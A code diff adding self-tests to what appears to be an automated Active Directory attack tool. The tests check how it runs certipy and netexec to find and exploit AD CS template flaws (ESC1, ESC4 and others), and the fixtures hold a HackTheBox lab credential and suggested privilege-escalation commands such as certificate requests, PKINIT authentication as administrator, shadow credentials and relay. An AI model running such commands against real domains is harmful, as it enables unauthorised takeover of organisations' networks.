@@ -4900,6 +4900,119 @@ def _selftest_impl():
     assert any("no llegó a enumerar" in t for _s, t in _certfail_res["findings"]), \
         _certfail_res["findings"]
 
+    # LDAPS roto → reintento automático por LDAP plano (operator-reported en vivo, HTB Voleur: 636
+    # 'tcpwrapped', certipy 5.1.0 moría con 'socket ssl wrapping error: [Errno 104] Connection reset
+    # by peer' pese a llevar '-k -target dc.voleur.htb' y la credencial ya validada por Kerberos).
+    # El nombre del flag se lee de la ayuda del certipy instalado ('-ldap-scheme' en v5).
+    _real_sfc = dict(_CERTIPY_SCHEME_FLAG_CACHE)
+    _CERTIPY_SCHEME_FLAG_CACHE.clear()
+    _ldaps_cmds = []
+    _CERT_OK_ESC1 = ("Certificate Authorities\n  0\n"
+                     "    CA Name                             : voleur-DC-CA\n"
+                     "    DNS Name                            : ca01.voleur.htb\n"
+                     "Certificate Templates\n  0\n"
+                     "    Template Name                       : VulnTpl\n"
+                     "    [!] Vulnerabilities\n"
+                     "      ESC1                              : Enrollee supplies subject and template allows client authentication.\n"
+                     "    [*] Remarks\n"
+                     "      ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation.\n")
+
+    def _fake_certipy_ldaps(cmd, timeout=None, quiet=False, **kw):
+        if cmd[0] == "FAKE_CERTIPY_LDAPS":
+            _ldaps_cmds.append(cmd)
+            if "-h" in cmd:
+                return 0, "usage: certipy find [-h] [-ldap-scheme ldap scheme] [-ldap-port port]"
+            if "-ldap-scheme" in cmd:
+                return 0, _CERT_OK_ESC1
+            return 0, ("[!] KRB5CCNAME environment variable not set\n"
+                       "[-] Got error: socket ssl wrapping error: [Errno 104] Connection reset by peer\n"
+                       "[-] Use -debug to print a stacktrace")
+        if any(m in cmd for m in _ENUM_MODS):
+            return 0, "LDAP 10.129.232.130 389 DC [+] (enum ok)"
+        return 0, "LDAP 10.129.232.130 389 DC [+] voleur.htb\\ryan.naylor:HollowOct31Nyt"
+    globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+        (lambda: "FAKE_NXC"), _fake_certipy_ldaps, (lambda: "FAKE_CERTIPY_LDAPS"))
+    _ldaps_res = _fp("reuse-ldap", "x", [389])
+    try:
+        _creds_enum(_ldaps_res, "FAKE_NXC", "ldap", "10.129.232.130", "ryan.naylor", "HollowOct31Nyt",
+                    False, False, True, 389, 389, None, domain="voleur.htb", use_krb=True,
+                    dc_host="dc.voleur.htb")
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+            _real_nxc_bin2, _real_run_capture, _real_certipy_bin)
+    _ldaps_finds = [c for c in _ldaps_cmds if "-h" not in c]
+    assert len(_ldaps_finds) == 2 and "-ldap-scheme" not in _ldaps_finds[0], _ldaps_finds
+    assert _ldaps_finds[1][_ldaps_finds[1].index("-ldap-scheme") + 1] == "ldap", _ldaps_finds[1]
+    _ldaps_steps = [s for s in _ldaps_res["steps"] if "certipy find" in s["cmd"]]
+    assert [s["ok"] for s in _ldaps_steps] == [False, True], _ldaps_steps
+    assert "-ldap-scheme ldap" in _ldaps_steps[1]["cmd"] and "Connection reset" in _ldaps_steps[1]["note"], _ldaps_steps[1]
+    assert not any("no llegó a enumerar" in t for _s, t in _ldaps_res["findings"]), _ldaps_res["findings"]
+    assert any(sv == "info" and "LDAP plano" in t and "-ldap-scheme ldap" in t for sv, t in _ldaps_res["findings"]), _ldaps_res["findings"]
+    assert any(sv == "critica" and "ESC1" in t and "ESC2" not in t for sv, t in _ldaps_res["findings"]), _ldaps_res["findings"]
+    # Los comandos SUGERIDOS heredan lo que este DC necesita: Kerberos + LDAP plano; 'req' apunta al
+    # host de la CA (DNS Name de la salida), no al DC; 'auth' (PKINIT, sin LDAP) no se toca.
+    _ldaps_req = next(n for n in _ldaps_res["next"] if n.startswith("certipy req") and "ESC1" in n)
+    assert "-k -target ca01.voleur.htb -ldap-scheme ldap" in _ldaps_req and "-template VulnTpl" in _ldaps_req, _ldaps_req
+    _ldaps_auth = next(n for n in _ldaps_res["next"] if n.startswith("certipy auth"))
+    assert " -k" not in _ldaps_auth and "-ldap-scheme" not in _ldaps_auth, _ldaps_auth
+    assert not any("ESC2 paso" in n or "ESC3 paso" in n for n in _ldaps_res["next"]), _ldaps_res["next"]   # los Remarks no son hallazgos
+    assert "_certipy_conn" not in _ldaps_res   # estado interno, no se persiste
+
+    # Dominio SIN AD CS: certipy imprime igualmente la cabecera 'Certificate Authorities : [!] Could
+    # not find any CAs' — antes eso bastaba para un 'AD CS presente (hay CA)' + el recordatorio de
+    # ESC5/10/12/14 en cualquier dominio sin CA. Y contraseña VACÍA → '-no-pass' (con '-p ""' certipy
+    # la pide por /dev/tty y deja el run parado).
+    _noca_cmds = []
+
+    def _fake_certipy_noca(cmd, timeout=None, quiet=False, **kw):
+        if cmd[0] == "FAKE_CERTIPY_NOCA":
+            _noca_cmds.append(cmd)
+            return 0, ("[*] Finding certificate templates\n[*] Found 0 certificate templates\n"
+                       "[*] Finding certificate authorities\n[*] Found 0 certificate authorities\n"
+                       "[*] Enumeration output:\n"
+                       "Certificate Authorities                 : [!] Could not find any CAs\n"
+                       "Certificate Templates                   : [!] Could not find any certificate templates\n")
+        if any(m in cmd for m in _ENUM_MODS):
+            return 0, "LDAP 10.0.0.1 389 DC01 [+] (enum ok)"
+        return 0, "LDAP 10.0.0.1 389 DC01 [+] corp.local\\blank:"
+    globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+        (lambda: "FAKE_NXC"), _fake_certipy_noca, (lambda: "FAKE_CERTIPY_NOCA"))
+    _noca_res = _fp("reuse-ldap", "x", [389])
+    try:
+        _creds_enum(_noca_res, "FAKE_NXC", "ldap", "10.0.0.1", "blank", "",
+                    False, False, True, 389, 389, None, domain="corp.local")
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+            _real_nxc_bin2, _real_run_capture, _real_certipy_bin)
+    assert len(_noca_cmds) == 1 and "-no-pass" in _noca_cmds[0] and "-p" not in _noca_cmds[0], _noca_cmds
+    assert next(s for s in _noca_res["steps"] if "certipy find" in s["cmd"])["ok"] is True
+    assert not any("AD CS" in t for _s, t in _noca_res["findings"]), _noca_res["findings"]
+    assert not any("ESC5/ESC10/ESC12/ESC14" in n for n in _noca_res["next"]), _noca_res["next"]
+
+    # Timeout del find (rc None): no hay resultado → 'no llegó a enumerar', nunca "limpio". Y un
+    # error de credencial/KDC NO dispara el reintento por LDAP plano (el canal no es el problema).
+    def _fake_certipy_timeout(cmd, timeout=None, quiet=False, **kw):
+        if cmd[0] == "FAKE_CERTIPY_TO":
+            return None, "[*] Finding certificate templates"
+        if any(m in cmd for m in _ENUM_MODS):
+            return 0, "LDAP 10.0.0.1 389 DC01 [+] (enum ok)"
+        return 0, "LDAP 10.0.0.1 389 DC01 [+] corp.local\\u:p"
+    globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+        (lambda: "FAKE_NXC"), _fake_certipy_timeout, (lambda: "FAKE_CERTIPY_TO"))
+    _cto_res = _fp("reuse-ldap", "x", [389])
+    try:
+        _creds_enum(_cto_res, "FAKE_NXC", "ldap", "10.0.0.1", "u", "p",
+                    False, False, True, 389, 389, None, domain="corp.local")
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+            _real_nxc_bin2, _real_run_capture, _real_certipy_bin)
+        _CERTIPY_SCHEME_FLAG_CACHE.clear()
+        _CERTIPY_SCHEME_FLAG_CACHE.update(_real_sfc)
+    assert next(s for s in _cto_res["steps"] if "certipy find" in s["cmd"])["ok"] is False
+    assert any(sv == "media" and "no llegó a enumerar" in t and "timeout" in t and "-dc-only" in t
+               for sv, t in _cto_res["findings"]), _cto_res["findings"]
+    assert sum(1 for s in _certfail_res["steps"] if "certipy find" in s["cmd"]) == 1, _certfail_res["steps"]   # KDC_ERR_*: sin reintento
+
     # Fixture multi-ESC (2.10.0 G6/7/8 + 2.20.0 G9/10 + 2.21.0 G11-15): ESC2/3/4/7/9/11/13/15/16 →
     # agente Any-Purpose on-behalf-of (ESC2), agente de inscripción (ESC3), reescritura a ESC1 (ESC4),
     # relay RPC (ESC11), issuance policy (ESC13), CA-officer + backup/certsync (ESC7), UPN-swap (ESC9),
@@ -9592,7 +9705,68 @@ def _selftest_impl():
                "Certificate Authorities\n  0\n    CA Name                             : CORP-DC01-CA\n")
     _pcf = _parse_certipy_find(_cf_out)
     assert _pcf["templates"] == ["VulnTemplate"] and _pcf["cas"] == ["CORP-DC01-CA"] and "ESC1" in _pcf["escs"]
-    assert _parse_certipy_find("") == {"templates": [], "cas": [], "escs": []}
+    assert _parse_certipy_find("") == {"templates": [], "cas": [], "escs": [], "esc_templates": {}, "ca_dns": []}
+    # Los ESC salen SOLO de '[!] Vulnerabilities', nunca de '[*] Remarks': certipy escribe ahí notas
+    # que NO son hallazgos ('ESC2/ESC3 Target Template: ... not a vulnerability by itself', 'ESC8:
+    # Channel Binding couldn't be verified') en cualquier plantilla/CA listada (formato verificado
+    # contra commands/find.py de certipy 4.8.2 y 5.1.0). Antes una plantilla ESC1 con esquema v1 se
+    # reportaba además como ESC2+ESC3 y la CA salía como ESC8 CRÍTICA sin serlo.
+    _cf_rem = ("Certificate Authorities\n  0\n"
+               "    CA Name                             : corp-CA\n"
+               "    DNS Name                            : ca01.corp.local\n"
+               "    [*] Remarks\n"
+               "      ESC8                              : Channel Binding couldn't be verified for HTTPS Web Enrollment.\n"
+               "Certificate Templates\n  0\n"
+               "    Template Name                       : TplA\n"
+               "    [!] Vulnerabilities\n"
+               "      ESC1                              : Enrollee supplies subject and template allows client authentication.\n"
+               "    [*] Remarks\n"
+               "      ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself.\n"
+               "      ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation.\n"
+               "  1\n"
+               "    Template Name                       : TplB\n"
+               "    [!] Vulnerabilities\n"
+               "      ESC4                              : User has dangerous permissions.\n"
+               "      ESC11                             : (sintético: comprueba el orden numérico)\n")
+    _pcf_rem = _parse_certipy_find(_cf_rem)
+    assert _pcf_rem["escs"] == ["ESC1", "ESC4", "ESC11"], _pcf_rem["escs"]   # ni ESC2/ESC3/ESC8; orden numérico
+    assert _pcf_rem["esc_templates"] == {"ESC1": ["TplA"], "ESC4": ["TplB"], "ESC11": ["TplB"]}, _pcf_rem
+    assert _pcf_rem["ca_dns"] == ["ca01.corp.local"] and _pcf_rem["cas"] == ["corp-CA"], _pcf_rem
+    # 'Certificate Authorities' se imprime SIEMPRE, también sin AD CS: no vale como "hay CA".
+    assert not _certipy_has_ca("Certificate Authorities                 : [!] Could not find any CAs\n"
+                               "Certificate Templates                   : [!] Could not find any certificate templates\n")
+    assert _certipy_has_ca(_cf_rem) and not _certipy_has_ca("")
+    # Cómo terminó el find: solo 'ok' permite afirmar algo sobre AD CS.
+    assert _certipy_find_status(0, "[-] Got error: socket ssl wrapping error: [Errno 104] Connection reset by peer") == "error"
+    assert _certipy_find_status(None, "[*] Finding certificate templates") == "timeout"
+    assert _certipy_find_status(1, "Traceback (most recent call last):\nImportError: x") == "crash"
+    assert _certipy_find_status(0, _cf_rem) == "ok" and _certipy_find_status(1, _cf_rem) == "ok"
+    assert _certipy_err_text("[!] KRB5CCNAME environment variable not set\n[-] Got error: socket ssl wrapping error\n"
+                             "[-] Use -debug to print a stacktrace") == "socket ssl wrapping error"
+    assert _certipy_err_text("todo bien") == ""
+    # El flag de esquema LDAP cambió de nombre entre versiones (ayudas reales de 5.1.0 y 4.8.2).
+    assert _certipy_scheme_flag_from_help("  [-ldap-scheme ldap scheme] [-ldap-port port]\n  -ldap-scheme ldap scheme\n"
+                                          "        LDAP connection scheme to use (default: ldaps)") == "-ldap-scheme"
+    assert _certipy_scheme_flag_from_help("  [-scheme ldap scheme] [-dc-ip ip address]\n  -scheme ldap scheme") == "-scheme"
+    assert _certipy_scheme_flag_from_help("usage: otra cosa") is None and _certipy_scheme_flag_from_help("") is None
+    # _certipy_add_conn: los comandos sugeridos heredan lo que el DC necesita, sin duplicar ni tocar
+    # 'auth'/'relay'/comentarios; 'req'/'ca' apuntan al host de la CA, el resto al DC.
+    _cac = _certipy_add_conn("certipy req -u a@corp.local -p X -ca CA -template T -dc-ip 10.0.0.1   # nota 'certipy req ... -x'",
+                             krb=True, dc_host="dc01.corp.local", ca_host="ca01.corp.local", scheme=("-ldap-scheme", "ldap"))
+    assert _cac.startswith("certipy req -k -target ca01.corp.local -ldap-scheme ldap -u a@corp.local"), _cac
+    assert _cac.endswith("   # nota 'certipy req ... -x'"), _cac   # el comentario no se toca
+    assert _certipy_add_conn(_cac, krb=True, dc_host="dc01.corp.local", ca_host="ca01.corp.local",
+                             scheme=("-ldap-scheme", "ldap")) == _cac   # idempotente
+    assert _certipy_add_conn("certipy shadow auto -u a@corp.local -p X -account V -dc-ip 10.0.0.1", krb=True,
+                             dc_host="dc01.corp.local", ca_host="ca01.corp.local") == \
+        "certipy shadow -k -target dc01.corp.local auto -u a@corp.local -p X -account V -dc-ip 10.0.0.1"
+    assert _certipy_add_conn("KRB5CCNAME=V.ccache certipy-ad req -k -dc-ip 10.0.0.1 -ca CA -template T", krb=True,
+                             dc_host="dc01.corp.local") == \
+        "KRB5CCNAME=V.ccache certipy-ad req -target dc01.corp.local -k -dc-ip 10.0.0.1 -ca CA -template T"
+    for _same in ("certipy auth -pfx administrator.pfx -dc-ip 10.0.0.1", "certipy relay -target 'rpc://10.0.0.1' -ca CA",
+                  "# si 'certipy req' falla con X: es de RED", "nxc ldap 10.0.0.1 -u a -p b -M adcs"):
+        assert _certipy_add_conn(_same, krb=True, dc_host="dc01.corp.local", scheme=("-ldap-scheme", "ldap")) == _same, _same
+    assert _certipy_add_conn("certipy find -u a@corp.local -p X -dc-ip 10.0.0.1") == "certipy find -u a@corp.local -p X -dc-ip 10.0.0.1"
 
     # 2.19.2 _certipy_req_auth_cmds: ESC1/ESC6 suplantan a administrator (-upn → .pfx administrator),
     # el resto (ESC2/ESC9/…) pide el cert tal cual (.pfx del propio usuario). 'ca'/'tpl' llegan ya quoted.
